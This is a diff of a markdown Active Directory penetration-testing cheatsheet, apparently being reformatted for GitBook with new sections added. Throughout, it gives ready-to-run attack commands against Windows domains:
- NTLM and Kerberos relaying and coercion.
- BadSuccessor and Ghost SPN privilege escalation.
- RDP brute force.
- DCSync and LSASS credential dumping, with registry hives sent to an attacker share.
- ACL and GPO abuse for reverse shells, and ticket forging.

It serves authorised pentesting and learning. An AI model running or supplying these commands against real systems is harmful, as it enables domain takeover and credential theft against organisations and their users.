@@ -21,7 +21,7 @@ I will try to put as many links as possible at the end of the page to direct to 
 
 ### Internal audit mindmap
 
-[Insane mindmap](https://orange-cyberdefense.github.io/ocd-mindmaps/img/pentest_ad_dark_2022_11.svg) by [@M4yFly](https://twitter.com/M4yFly).
+{% embed url="https://orange-cyberdefense.github.io/ocd-mindmaps/img/mindmap_ad_dark_classic_2025.03.excalidraw.svg" %}
 
 ### Find the domain and the DCs
 
@@ -33,7 +33,7 @@ Then the DNS is generally installed on the DC : `nslookup domain.local`
 
 Create a wordlist of usernames from list of `Surname Name`
 
-[Code here](https://gist.githubusercontent.com/superkojiman/11076951/raw/74f3de7740acb197ecfa8340d07d3926a95e5d46/namemash.py)
+{% embed url="https://gist.githubusercontent.com/superkojiman/11076951/raw/74f3de7740acb197ecfa8340d07d3926a95e5d46/namemash.py" %}
 
 ```bash
 python3 namemash.py users.txt > usernames.txt
@@ -43,8 +43,8 @@ python3 namemash.py users.txt > usernames.txt
 
 What to do when you are plugged on the network without creds.
 
-* NTLM authentication capture on the wire with [Responder](/books/cheatsheets-82c/page/active-directory-python-edition#bkmrk-responder) poisoning, maybe in NTLMv1 ?
-* [Relay the NTLM authentications](/books/cheatsheets-82c/page/active-directory-python-edition#bkmrk-ntlm-and-kerberos-re) to interesting endpoints, be careful to the signing
+* NTLM authentication capture on the wire with [Responder](active-directory-python.md#responder) poisoning, maybe in NTLMv1 ?
+* [Relay the NTLM authentications](active-directory-python.md#ntlm-relay) to interesting endpoints, be careful to the signing
   * SMB socks to list/read/write the shares
   * LDAP to dump the directory
   * LDAPS (or maybe SMB if signing not required) to add a computer account
@@ -82,7 +82,7 @@ Then sniff with Wireshark. When it is finish, save the trace in a `.pcap` file a
 python3 ./Pcredz -f extract.pcap
 ```
 
-* [Poison the DHCPv6](/books/cheatsheets-82c/page/active-directory-python-edition#bkmrk-mitm6) answer to receive NTLM or Kerberos authentication
+* [Poison the DHCPv6](active-directory-python.md#mitm6) answer to receive NTLM or Kerberos authentication
   * NTLM auths can be relayed with `ntlmrelayx`
   * Kerberos auths can be relayed with `krbrelayx` to HTTP endpoints (ADCS, SCCM AdminService API)
 * Search for a domain account
@@ -91,7 +91,6 @@ python3 ./Pcredz -f extract.pcap
 ```bash
 # Check SMB Guest logon and Null session
 nxc smb <targets>
-
 
 # SMB Null/Anonymous session on a DC
 nxc smb <DC_IP> -u '' -p '' --users
@@ -126,7 +125,7 @@ password
 P@ssw0rd
 ```
 
-* Look for juicy [CVEs](/books/cheatsheets-82c/page/active-directory-python-edition#bkmrk-cves)
+* Look for juicy [CVEs](active-directory-python.md#cves)
 * Search for devices like printers, routers, or similar stuff with default creds
 
 In case a printer (or something similar) has an LDAP account, but use the `SASL` authentication family instead of `SIMPLE`, the classic LDAP passback exploitation with a `nc` server will not be sufficient to retrieve the credentials in clear text. Instead, use a custom LDAP server that only offer the weak `PLAIN` and `LOGIN` protocols. [This Docker](https://github.com/pedrojosenavasperez/ldap-passback-docker) permits to operate with weak protocols.
@@ -148,11 +147,58 @@ tshark -i any -f "port 389" \
 
 ### AD oriented
 
+* [Bypassing NTLM Signing Through Reauthentication](https://specterops.io/blog/2026/10/23/ldap-signing-bypass-ntlm-relay/)
+
+```bash
+ntlmrelayx.py -t ldap://<DC_IP> --reauth-bypass domain/user1:password --shadow-credentials --no-dump --no-da --no-acl -smb2support
+```
+
+* [KerberLoss and ResetNightmare](https://www.semperis.com/blog/identity-crisis-novel-vulnerabilities-leading-to-kerberos-downgrade-dos-and-full-domain-takeover/) - CVE-2026-25177/CVE-2026-27912
+
+Presented in the Active Directory cheatsheets.
+
+* [BadSuccessor](https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory)
+
+```bash
+# Find users with sufficient privileges on OUs with NetExec
+netexec ldap $DC_ADDR -u $USERNAME -p $PASSWORD -M badsuccessor
+```
+
+Then, the exploitation can be performed with Impacket or [BadSuccessor.py](https://github.com/cybrly/badsuccessor).
+
+```bash
+# Search for vulnerable OU
+badsuccessor.py domain/user:password -dc-ip <DC_IP> -action search
+
+# Setup the DMSA (by default, target Administrator)
+badsuccessor.py domain/user:password -dc-ip <DC_IP> -action add -target-ou <OU_DN> -method LDAPS
+
+# Ticket request and code execution
+getST.py domain/user:password -dc-ip <DC_IP> -impersonate <DMSA_NAME> -dmsa -self
+export KRB5CCNAME=./dMSA_ticket.ccache
+netexec smb <DC_HOSTNAME> -k --use-kcache
+```
+
+* [CVE-2025-58726](https://www.semperis.com/blog/exploiting-ghost-spns-and-kerberos-reflection-for-smb-server-privilege-elevation/) - Ghost SPN
+
+```bash
+#Create a DNS record matching the ghost SPN, and pointing to the attacker IP
+dnstool.py -u 'domain.local\user1' -p password -a add -r $GHOST -d <attacker_IP> <DC_IP>
+
+#Trigger a Kerberos authentication from the target
+PetitPotam.py -u user1 -p password -d domain.local -dc-ip <DC_IP> <attacker_IP> <target_IP>
+
+#Reflective relay the Kerberos authentication to the target
+krbrelayx.py -t smb://target.domain.local -c "whoami /all"
+```
+
 * [CVE-2025-33073](https://www.synacktiv.com/publications/ntlm-reflection-is-dead-long-live-ntlm-reflection-an-in-depth-analysis-of-cve-2025) - NTLM Reflective relay
 
 Permits to relay a SMB authentication from a machine to itself, with SYSTEM privileges thanks to Local NTLM authentication. SMB signing must not be enforced **to relay from SMB to SMB**.
 
 If services such as WinRM/S, MSSQL, or HTTP/S are active on the machine (Windows Servers or ADCS PKI, for example), relaying is still possible, even with signing or EPA enabled! Only a complete patch truly blocks it. **The only exceptions are LDAPS and RPC**.
+
+See evolutions here [part 1](https://www.synacktiv.com/en/publications/bypassing-windows-authentication-reflection-mitigations-for-system-shells-part-1) and here [part 2](https://www.synacktiv.com/en/publications/bypassing-windows-authentication-reflection-mitigations-for-system-shells-part).
 
 ```bash
 #Check if a computer is vulnerable
@@ -160,7 +206,7 @@ nxc smb <target> -u user1 -p password -M ntlm_reflection
 
 #Setup DNS
 dnstool.py -u 'domain.local\user1' -p password -a add -r $TARGET_NETBIOS1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA -d <attacker_IP> <DC_IP>
-	# Or, to target any computer
+    # Or, to target any computer
 dnstool.py -u 'domain.local\user1' -p password -a add -r localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA -d <attacker_IP> <DC_IP>
 
 #Coerce
@@ -171,6 +217,7 @@ ntlmrelayx.py -t <target_FQDN> -smb2support -socks
 ntlmrelayx.py -t mssql://<target_FQDN> -smb2support -socks
 ntlmrelayx.py -t winrms://<target_FQDN> -smb2support -socks
 ```
+
 * SPNEGO RCE (CVE-2022-37958) - No public POC for the moment
 * [PetitPotam pre-auth](https://github.com/topotam/PetitPotam) (CVE-2022-26925)
 
@@ -288,7 +335,7 @@ Before sending the email, run Responder to intercept the NTLM hash.
 
 ### For local privesc
 
-Look at the [Active Directory cheatsheet](/books/cheatsheets-82c/page/active-directory) for this part.
+Look at the Active Directory cheatsheet for this part.
 
 ## Domain Enumeration
 
@@ -360,7 +407,7 @@ nxc smb <targets_file> -u user1 -p password
 
 #### Find local admins on a domain machine
 
-[lookupadmins.py](https://gist.github.com/ropnop/7a41da7aabb8455d0898db362335e139)
+https://gist.github.com/ropnop/7a41da7aabb8455d0898db362335e139
 
 ```bash
 python3 lookupadmins.py domain.local/user1:password@<target_IP>
@@ -534,7 +581,7 @@ dacledit.py -action read -target-sid <target_SID> -dc-ip <DC_IP> domain.local/us
 These are the rights a principal has against another object
 
 ```bash
-dacledit.py -action read -target <target_samAccountName> -principal <principal_samAccountName> <-dc-ip <DC_IP> domain.local/user1:password
+dacledit.py -action read -target <target_samAccountName> -principal <principal_samAccountName> -dc-ip <DC_IP> domain.local/user1:password
 ```
 
 ### Trusts
@@ -650,7 +697,7 @@ A tool to gather LDAP information through the ADWS service with SOAP queries ins
 
 ### AD Miner
 
-[AD Miner](https://github.com/Mazars-Tech/AD\_Miner) is another solution to display BloodHound data into a web based GUI. It is usefull for its **Smartest paths** feature that permits to display the, sometimes longer, but simpler compromission path (for example, when the shortest path implies a `ExecuteDCOM` edge).
+[AD Miner](https://github.com/Mazars-Tech/AD_Miner) is another solution to display BloodHound data into a web based GUI. It is usefull for its **Smartest paths** feature that permits to display the, sometimes longer, but simpler compromission path (for example, when the shortest path implies a `ExecuteDCOM` edge).
 
 ### MSSQL
 
@@ -693,16 +740,36 @@ nxc smb <target> -u user1 -p password -M schtask_as -o USER=user2 CMD=<CMD>
 nxc smb <target> -u user1 -p password -M schtask_as -o USER=user2 CMD=certreq CA=<CA_Name> TEMPLATE=User
 ```
 
+### RDP
+
+#### Brute force
+
+```bash
+netexec rdp <target_IP> -u users.txt -p passwords.txt --no-bruteforce
+```
+
+#### Connection
+
+```bash
+xfreerdp /u:user1 /p:password /v:<target_IP> /d:domain.local
+
+# With PtH
+xfreerdp /u:domain.local\\user1 /pth:<NT_hash> /v:<target_IP>:3389
+
+# Without a GUI
+netexec rdp <target_IP> -u user1 -p password -x <cmd>
+```
+
 ### WMI
 
 ```bash
 wmiexec.py domain.local/user1:password@<target>
 ```
 
-### ShellBrowserWindow DCOM object
+### DCOM
 
 ```bash
-dcomexec.py domain.local/user1:password@<target>
+dcomexec.py domain.local/user1:password@<target> -object MMC20
 ```
 
 ### Credentials gathering
@@ -729,7 +796,7 @@ python3 get_bootkey.py
 
 #Dump through remote registry
 reg.py -o \\<attacker_IP>\share domain.local/user1:password@<target> backup
-reg.py domain.local/user1:password@<target> query -keyName 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\WinLogon'
+reg.py domain.local/user1:password@<target> query -keyName 'HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\WinLogon' 
 
 #Dump with an alternative method, regsecrets.py, more discreet
 regsecrets.py domain.local/user1:password@target.domain.local
@@ -744,9 +811,9 @@ lsassy -u user1 -p password -d domain.local <target>
 
 minidump domain.local/user1:password@dc.domain.local:/C$/Windows/Temp/lsass.dmp
 
-
+#Make a DCSync attack on all the users (NT hashes, Kerberos AES key, etc)
 # Impacket
-  # Via DRSUAP
+  # Via DRSUAPI
 secretsdump.py domain.local/user1:password@<DC>
   # Via NTDSUTIL
 secretsdump.py domain.local/user1:password@<DC> -use-vss -just-dc
@@ -767,6 +834,7 @@ secretsdump.py -just-dc-user 'krbtgt' -just-dc-ntlm domain.local/user1:password@
     #Attempt to dump all the users' hashes even the ones in the Denied list
     #Low privileged credentials are needed in the command for the SAMR enumeration
 keylistattack.py -rodcNo <krbtgt_number> -rodcKey <krbtgt_aes_key> -full domain.local/user1:password@RODC-server
+
     #Attempt to dump a specific user's hash
 keylistattack.py -rodcNo <krbtgt_number> -rodcKey <krbtgt_aes_key> -t user1 -kdc RODC-server.domain.local LIST
 
@@ -864,7 +932,7 @@ RemoteMonologue.py domain/user1:password@target -auth-to <attacker_netbios@80> -
 
 ### Pass the Challenge
 
-This technique permits to retrieve the NT hashes from a LSASS dump when Credential Guard is in place. This[ modified version of Pypykatz](https://github.com/ly4k/Pypykatz) must be used to parse the LDAP dump. Full explains [here](https://research.ifcr.dk/pass-the-challenge-defeating-windows-defender-credential-guard-31a892eee22).
+This technique permits to retrieve the NT hashes from a LSASS dump when Credential Guard is in place. This[ modified version of Pypykatz](https://github.com/ly4k/Pypykatz) must be used to parse the LSASS dump. Full explains [here](https://research.ifcr.dk/pass-the-challenge-defeating-windows-defender-credential-guard-31a892eee22).
 
 This attack is presented in the Active Directory cheatsheet.
 
@@ -886,7 +954,7 @@ nxc smb -u user1 -p password -M impersonate -o MODULE=list
  nxc smb -u user1 -p password -M impersonate -o MODULE=adduser TOKEN=<token_id> CMD="user2 password 'Domain Admins' \\dc.domain.local"
 ```
 
-* With **SeImpersonatePrivilege and SeAssignPrimaryToken**, if a privileged user's token is present on the machine, it is possible to execute comands on the machine as him:
+* With **SeImpersonatePrivilege and SeAssignPrimaryToken**, if a privileged user's token is presents on the machine, it is possible to execute comands on the machine as him:
 
 ```bash
  nxc smb -u user1 -p password -M impersonate -o MODULE=exec TOKEN=<token_id> CMD=<command>
@@ -944,7 +1012,9 @@ How to deal with the **Active Directory Integrated DNS** and redirect the NTLM a
 * But it is not possible to change or delete a record we are not owning
 * By default, the DNS will be used first for name resolution in the AD, and then NBT-NS, LLMNR, etc
 
+{% hint style="info" %}
 If the **wilcard record** (\*) doesn't exist, we can create it and all the authentications will arrive on our listener, except if the WPAD configuration specifically blocks it.
+{% endhint %}
 
 #### Wildcard attack
 
@@ -968,7 +1038,7 @@ python3 dnstool.py -u "domain.local\user1" -p "password" -a ldapdelete -r "*" <D
 
 #### SCCM / MECM - PXE boot
 
-Check the dedicated [page](/books/cheatsheets-82c/page/system-center-configuration-manager).
+Check the dedicated page.
 
 #### WSUS
 
@@ -1184,7 +1254,8 @@ bloodyAD --host <DC_IP> -u "priv_usr" -p password set object "CN=low_priv,CN=Use
 
 #### On any objects
 
-##### WriteOwner
+{% tabs %}
+{% tab title="WriteOwner" %}
 With this rights on a user it is possible to become the "owner" (**Grant Ownership**) of the account and then change our ACLs against it
 
 ```bash
@@ -1194,8 +1265,9 @@ dacledit.py -action write -target user2 -principal user1 -rights ResetPassword -
 #And change the password
 net rpc password user2 -U 'domain.local'/'user1'%'password' -S DC.domain.local
 ```
+{% endtab %}
 
-##### WriteDacl
+{% tab title="WriteDacl" %}
 With this rights we can modify our ACLs against the target, and give us **GenericAll** for example
 
 ```bash
@@ -1207,10 +1279,13 @@ In case where you have the right against a container or an OU, it is possible to
 ```bash
 dacledit.py -inheritance -action write -target 'CN=Users,DC=domain,DC=local' -principal user1 -rights FullControl -ace-type allowed -dc-ip <DC_IP> 'domain.local'/'user1':'password'
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On an user
 
-##### WriteProperty
+{% tabs %}
+{% tab title="WriteProperty" %}
 * ShadowCredentials
 
 ```bash
@@ -1225,23 +1300,29 @@ We can then request a ST without special privileges. The ST can then be "**Kerbe
 GetUserSPNs.py -request-user user2 -dc-ip <DC_IP> domain.local/user1:password
 ```
 
-**New SPN must be unique in the domain**
+{% hint style="danger" %}
+New SPN must be unique in the domain
+{% endhint %}
 
 ```bash
 #Set SPN on all the possible users, request the ticket and delete the SPN
 targetedKerberoast.py -u user1 -p password -d domain.local --only-abuse
 ```
+{% endtab %}
 
-##### User-Force-Change-Password
+{% tab title="User-Force-Change-Password" %}
 With enough permissions on a user, we can change his password
 
 ```bash
 net rpc password user2 -U 'domain.local'/'user1'%'password' -S DC.domain.local
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On a computer
 
-##### WriteProperty
+{% tabs %}
+{% tab title="WriteProperty" %}
 * ShadowCredentials
 
 ```bash
@@ -1249,8 +1330,9 @@ pywhisker.py -t computer$ -a add -u user1 -p password -d domain.local -dc-ip <DC
 ```
 
 * Kerberos RBCD
+{% endtab %}
 
-##### AllExtendedRights
+{% tab title="AllExtendedRights" %}
 * ReadLAPSPassword
 
 ```bash
@@ -1262,10 +1344,13 @@ nxc ldap <DC_IP> -u user1 -p password -M laps -o computer="<target>"
 ```bash
 ldeep ldap -u user1 -p password -d domain.local -s <LDAP_server_IP> gmsa
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On a RODC
 
-##### GenericWrite
+{% tabs %}
+{% tab title="GenericWrite" %}
 * Obtain local admin access
 
 Change the `managedBy` attribute value and add a controlled user. He will automatically gain admin rights.
@@ -1276,7 +1361,6 @@ It is possible to modify the `msDS-NeverRevealGroup` and `msDS-RevealOnDemandGro
 
 ```bash
 powerview domain.local/user1:Password123@RODC-server.domain.local
-
 #First, add a domain admin account to the msDS-RevealOnDemandGroup attribute
 #Then, append the Allowed RODC Password Replication Group group
 PV > Set-DomainObject -Identity RODC-server$ -Set msDS-RevealOnDemandGroup='CN=Administrator,CN=Users,DC=domain,DC=local'
@@ -1285,13 +1369,13 @@ PV > Set-DomainObject -Identity RODC-server$ -Append msDS-RevealOnDemandGroup='C
 #If needed, remove the admin from the msDS-NeverRevealGroup attribute
 PV > Set-DomainObject -Identity RODC-server$ -Clear msDS-NeverRevealGroup
 ```
+{% endtab %}
 
-##### WriteProperty
+{% tab title="WriteProperty" %}
 **WriteProperty** on the `msDS-NeverRevealGroup` and `msDS-RevealOnDemandGroup` lists is sufficient to modify them. Obtain the `krbtgt_XXXXX` key is still needed to forge RODC Golden Ticket.
 
 ```bash
 powerview domain.local/user1:Password123@RODC-server.domain.local
-
 #First, add a domain admin account to the msDS-RevealOnDemandGroup attribute
 #Then, append the Allowed RODC Password Replication Group group
 PV > Set-DomainObject -Identity RODC-server$ -Set msDS-RevealOnDemandGroup='CN=Administrator,CN=Users,DC=domain,DC=local'
@@ -1300,19 +1384,25 @@ PV > Set-DomainObject -Identity RODC-server$ -Append msDS-RevealOnDemandGroup='C
 #If needed, remove the admin from the msDS-NeverRevealGroup attribute
 PV > Set-DomainObject -Identity RODC-server$ -Clear msDS-NeverRevealGroup
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On a group
 
-##### WriteProperty/AllExtendedRights/GenericWrite Self
+{% tabs %}
+{% tab title="WriteProperty/AllExtendedRights/GenericWrite Self" %}
 With one of this rights we can add a new member to the group
 
 ```bash
 net rpc group addmem <group> user2 -U domain.local/user1%password -S <DC_IP>
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On a GPO
 
-##### WriteProperty on a GPO
+{% tabs %}
+{% tab title="WriteProperty on a GPO" %}
 * We can update a GPO with a scheduled task for example to obtain a reverse shell
 
 ```bash
@@ -1324,14 +1414,14 @@ net rpc group addmem <group> user2 -U domain.local/user1%password -S <DC_IP>
 ```bash
 ./pygpoabuse.py domain.local/user1 -hashes lm:nt -gpo-id "<GPO_ID>"
 ```
+{% endtab %}
 
-##### Manage Group Policy Links
-
-Whith this right or `GenericWrite` on a GPO we can manipulate its `gPLink` attribute in order to apply an evil GPO to all the children of a descendant OU, even the ones with `adminCount=1`.
+{% tab title="Manage Group Policy Links" %}
+Whith this right or `GenericWrite` on a GPO we can manipulate its `gPLink` attribute in order to apply an evil GPO to all the children of a descendant OU, even the the ones with `adminCount=1`.
 
 All the explains about this attack are presented [here](https://www.synacktiv.com/publications/ounedpy-exploiting-hidden-organizational-units-acl-attack-vectors-in-active-directory). The attack will defer if the final target is a user or a machine account.
 
-###### Machine
+**Machine**
 
 * Create a new Windows Server virtual machine connected to the network and install the domain controler features on it. Register it under a subdomain of the current domain (`evil.domain.local`)
 * Create an empty GPO on this DC
@@ -1366,7 +1456,7 @@ python3 dnstool.py -u 'domain.local\user1' -p password -r 'evil' -a add -d <atta
 sudo python3 OUned.py --config config.ini
 ```
 
-###### User
+**User**
 
 * Similarly, create an evil domain controler and a computer account with a `LDAP` SPN
 * Create a second evil DC with the same domain as the target domain (`domain.local`). As the first evil DC, reset and retrieve its password
@@ -1390,15 +1480,17 @@ python3 dnstool.py -u 'domain.local\user1' -p password -r 'evil2' -a add -d <att
 ```bash
 sudo python3 OUned.py --config config.ini
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On an OU
 
-##### GenericWrite
-
+{% tabs %}
+{% tab title="GenericWrite" %}
 With at least **GenericWrite** on an OU, it it possible to perform the same attacks presented in the GPO section with **Manage Group Policy Links**.
+{% endtab %}
 
-##### Create msDS-DelegatedManagedServiceAccount or Create all child objects
-
+{% tab title="Create msDS-DelegatedManagedServiceAccount or Create all child objects" %}
 This is the BadSuccessor attack, presented in great details [here](https://www.akamai.com/blog/security-research/abusing-dmsa-for-privilege-escalation-in-active-directory). At least one Domain Controller must be a Windows Server 2025 to perform this attack (this permits to work with dMSA accounts).
 
 ```bash
@@ -1406,31 +1498,35 @@ This is the BadSuccessor attack, presented in great details [here](https://www.a
 nxc ldap <DC_IP> -u user1 -p password -M badsuccessor
 
 # Enumerate and exploit with BadSuccessor.py
-	# Enumerate schema
+    # Enumerate schema
 python3 badsuccessor.py -u user1 -p password -d domain.local --check-schema
-	# Find ALL writable OUs with detailed permissions
+    # Find ALL writable OUs with detailed permissions
 python3 badsuccessor.py -u user1 -p password -d domain.local --enumerate
-	# Attack with Administrator privs inheritance
+    # Attack with Administrator privs inheritance
 python3 badsuccessor.py -u user1 -p password -d domain.local --attack --target Administrator --ou-dn <OU_DN> --dmsa-description "Pentest"
-	# Extract credentials from the tickets' key package
+    # Extract credentials from the tickets' key package
 python3 badsuccessor.py -u user1 -p password -d domain.local  --extract-creds --targets Administrator,krbtgt,svc_sql
 ```
+{% endtab %}
+{% endtabs %}
 
 #### On the domain/forest
 
-##### DS-Replication-Get-Changes + DS-Replication-Get-Changes-All
-
+{% tabs %}
+{% tab title="DS-Replication-Get-Changes + DS-Replication-Get-Changes-All " %}
 We can **DCSync**
+{% endtab %}
 
-##### DS-Replication-Get-Changes + DS-Replication-Get-Changes-In-Filtered-Set
-
+{% tab title="DS-Replication-Get-Changes + DS-Replication-Get-Changes-In-Filtered-Set" %}
 It is possible to realize a **DirSync** attack, as presented [here](https://simondotsh.com/infosec/2022/07/11/dirsync.html). This attack is presented in the Active Directory cheatsheet.
+{% endtab %}
+{% endtabs %}
 
 ### Account Operators
 
 The members of this group can add and modify all the non admin users and groups. Since **LAPS ADM** and **LAPS READ** are considered as non admin groups, it's possible to add an user to them, and read the LAPS admin password. They also can manage the **Server Operators** group members which can authenticate on the DC.
 
-Another possibility, is to configure an AORTA attack, presented in [this section](/books/cheatsheets-82c/page/active-directory#bkmrk-account-operators-re).
+Another possibility, is to configure an AORTA attack, presented in [this section](active-directory-python.md#account-operators-replicating-trust-attack-aorta).
 
 #### Add user to LAPS groups
 
@@ -1534,7 +1630,7 @@ nxc smb <target> -u user1 -p password -X 'robocopy "C:\tmp" "\\dc.domain.local\S
 
 ### Key Admins
 
-Members of this group can perform [Shadow Credentials](/books/cheatsheets-82c/page/active-directory-python-edition#bkmrk-on-a-computer) attacks against any objects, including the domain controllers.
+Members of this group can perform [Shadow Credentials](active-directory-python.md#on-a-computer) attacks against any objects, including the domain controllers.
 
 ### AD Recycle Bin
 
@@ -1559,8 +1655,8 @@ sed -i 's/ Random/ 1122334455667788/g' Responder/Responder.conf
 Catch all the possible hashes on the network (coming via LLMNR, NBT-NS, DNS spoofing, etc):
 
 ```bash
-# Responder with WPAD injection, Proxy-Auth, DHCP, DHCP-DNS and verbose
-responder -I interface_to_use -wPdDv
+# Responder with Proxy-Auth, DHCP4+6, DHCP-DNS, WebDav Error code, DNSSL and RDNSS
+responder -I interface_to_use -dDPE --rdnss and --dnssl evil.domain.local --dhcpv6
 ```
 
 With enough privileges on a machine, NTLMv1 can be detected like this:
@@ -1576,7 +1672,7 @@ Force NTLM downgrade to NTLMv1 (will break the authentications if v1 is disabled
 responder -I interface_to_use -wdDv --lm --disable-ess
 ```
 
-**NTLMv1** response can be cracked on [crash.sh](https://crack.sh/) (we miss you guy).
+**NTLMv1** response can be cracked on [ntlmv1.com](https://ntlmv1.com/).
 
 #### Leak Files
 
@@ -1747,7 +1843,7 @@ ntlmrelayx.py -t smb://dc_IP --smb-add-computer EVILPC
 
 * Kerberos Delegation
 
-Kerberos RBCD are detailled in the following section.
+Kerberos RBCD are detailled in the following section
 
 ```bash
 #Create a new computer account through LDAPS and enabled RBCD
@@ -1775,7 +1871,7 @@ ntlmrelayx.py -tf targets.txt -wh attacker.domain.local -6 -l loot.txt -socks
 
 * Targeting GPO
 
-Attack GPO from an unauthenticated point of view (by intercepting a NTLM authentication) cannot be performed only through LDAP, since the Group Policy Template needs to be modified via SMB. Read this [article](https://www.synacktiv.com/publications/gpoddity-exploiting-active-directory-gpos-through-ntlm-relaying-and-more) to better understand.
+Attack GPO from an unauthenticated point of view (by intercepting a NTLM authentication) cannot be performed only through LDAP, since the Group Policy Template needs to be modified via SMB. Read this article to better understand : [https://www.synacktiv.com/publications/gpoddity-exploiting-active-directory-gpos-through-ntlm-relaying-and-more](https://www.synacktiv.com/publications/gpoddity-exploiting-active-directory-gpos-through-ntlm-relaying-and-more)
 
 First, use ntlmrelayx to obtain full rights on the GPC via LDAP for a controlled account (or create a new one)
 
@@ -1806,9 +1902,9 @@ ntlmrelayx -t winrms://target.domain.local -smb2support
 nc 127.0.0.1 11000
 ```
 
-* [CVE-2025-33073](/books/cheatsheets-82c/page/active-directory-python-edition#bkmrk-ad-oriented)
-* [ADCS ESC8 & 11](/books/cheatsheets-82c/page/active-directory-certificate-services#bkmrk-relay-attacks---esc8)
-* [SCCM primary site takeover](/books/cheatsheets-82c/page/active-directory-python-edition#bkmrk-sccm-%2F-mecm)
+* [CVE-2025-33073](active-directory-python.md#a-d-oriented)
+* [ADCS ESC8 & 11](ad-cs.md#relay-attacks-esc8-11)
+* [SCCM primary site takeover](active-directory-python.md#sccm-mecm)
 
 #### krbrelayx
 
@@ -1861,9 +1957,11 @@ krbrelayx.py --target 'http://CA/certsrv/' -ip <attacker_IP> --adcs --template U
 
 Permits to relay a SMB authentication from a machine to itself, with SYSTEM privileges thanks to Local NTLM authentication. SMB signing must not be enforced.
 
+View evolutions here [part 1](https://www.synacktiv.com/en/publications/bypassing-windows-authentication-reflection-mitigations-for-system-shells-part-1) and here [part 2](https://www.synacktiv.com/en/publications/bypassing-windows-authentication-reflection-mitigations-for-system-shells-part).
+
 ```bash
 dnstool.py -u 'domain.local\user1' -p password -a add -r $TARGET_NETBIOS1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA -d <attacker_IP> <DC_IP>
-	# Or, to target any computer
+    # Or, to target any computer
 dnstool.py -u 'domain.local\user1' -p password -a add -r localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA -d <attacker_IP> <DC_IP>
 ```
 
@@ -1882,9 +1980,11 @@ PetitPotam.py -u user1 -p password -d domain.local $TARGET_NETBIOS1UWhRCAAAAAAAA
 krbrelayx.py -t TARGET.DOMAIN.LOCAL -smb2support
 ```
 
+* [Ghost SPN](active-directory-python.md#a-d-oriented)
+
 #### krbjack
 
-A [tool](https://github.com/almandin/krbjack) to perform DNS updates thanks to the `ZONE_UPDATE_UNSECURE` flag in the DNS configuration. Perform a MiTM between any client and a target machine by changing its DNS resolution, forward all the packets to the specified ports, and steal the `AP_REQ` packets on the fly to reuse them.
+A tool ([https://github.com/almandin/krbjack](https://github.com/almandin/krbjack)) to perform DNS updates thanks to the `ZONE_UPDATE_UNSECURE` flag in the DNS configuration. Perform a MiTM between any client and a target machine by changing its DNS resolution, forward all the packets to the specified ports, and steal the `AP_REQ` packets on the fly to reuse them.
 
 The port list is really **important** and must match all the open ports on the target to perform all thge forward. If not, a DOS will occure since clients will not be able to reach the services.
 
@@ -1961,6 +2061,8 @@ To impersonate the user, Service for User (S4U) extension is used which provides
 * Service for User to Self (**S4U2self**) - Allows a service to obtain a forwardable ST to itself on behalf of a user with just the user principal name without supplying a password. The service account must have the **TRUSTED\_TO\_AUTHENTICATE\_FOR\_DELEGATION** – T2A4D UserAccountControl attribute.
 * Service for User to Proxy (**S4U2proxy**) - Allows a service to obtain a ST to a second service on behalf of a user.
 
+Think about `-altservice` to specify an alternate service in the requested final ST.
+
 #### Enumerate users and computers with CD enabled
 
 ```bash
@@ -1985,7 +2087,7 @@ In this case, it is not possible to use **S4U2self** to obtain a forwardable ST 
 
 ### Resource-based constrained delegation
 
-[Wagging the Dog](https://shenaniganslabs.io/2019/01/28/Wagging-the-Dog.html)
+{% embed url="https://shenaniganslabs.io/2019/01/28/Wagging-the-Dog.html" %}
 
 With RBCD, this is the resource machine (the machine that receives delegation) which has a list of services that can delegate to it. This list is specified in the attribute `msds-allowedtoactonbehalfofotheridentity` and the computer can modified its own attribute (really usefull in NTLM relay attack scenario).
 
@@ -2031,7 +2133,7 @@ export KRB5CCNAME=./Administrator.ccache
 
 ```bash
 addcomputer.py -computer-name 'ControlledComputer$' -computer-pass 'ComputerPassword' -domain-netbios domain.local 'domain.local/user1:password'
-rbcd.py -action write -delegate-from ControlledComputer$ -delegate-to ServiceB$ domain.local/ControlledComputer$:ComputerPassword
+rbcd.py -action write -delegate-from ControlledComputer$ -delegate-to ServiceB$ 'domain.local/user1:password'
 ```
 
 * Use the **S4USelf** function with the fake machine (on an arbitrary SPN) to create a forwardable ticket for a wanted user (not **protected**)
@@ -2096,7 +2198,7 @@ getST.py -spn 'cifs/serviceC.domain.local' -additional-ticket ./administrator.cc
 
 In case where you have sufficient rights to configure an RBCD on a machine (for example with an unsigned authentication coerce via HTTP) but `ms-ds-machineaccountquota` equals 0, there is no ADCS with the HTTP endpoint and the Shadow Credentials attack is not possible (domain level to 2012 for example), you can realize a RBCD from a SPN-less user account. An interesting example is present [here](https://twitter.com/snovvcrash/status/1595814518558543874).
 
-* Configure the machine account to trust the user account you control (NTLM Relay, with the machine account's creds,...)
+* Configure the machine account to trust the user account you control ([NTLM relay](active-directory-python.md#ntlmrelayx), with the machine account's creds,...)
 * Obtain a TGT for the user via pass-the-hash and extract the session key from it with this [PR](https://github.com/SecureAuthCorp/impacket/pull/1201):
 
 ```bash
@@ -2180,6 +2282,8 @@ ticketer.py -domain domain.local -domain-sid <domain_SID> -nthash <krbtgt_hash> 
 This attack is presented in the Active Directory cheatsheet.
 
 ### Silver ticket
+
+The hash to specify is the account's hash where the service is running (the machine account's hash fo example).
 
 ```bash
 ticketer.py -domain domain.local -domain-sid <domain_SID> -spn 'cifs/target' -nthash <account_hash> -user-id <target_RID> -duration <ticket_lifetime_in_day> <target_user>
@@ -2310,6 +2414,7 @@ secretsdump.py -just-dc-user '<current_forest/target_forest$>' domain.local/Admi
 
 `ticketer.py` doesn't work really well with inter-realm TGT, it's preferable to use **Mimikatz** for this one.
 
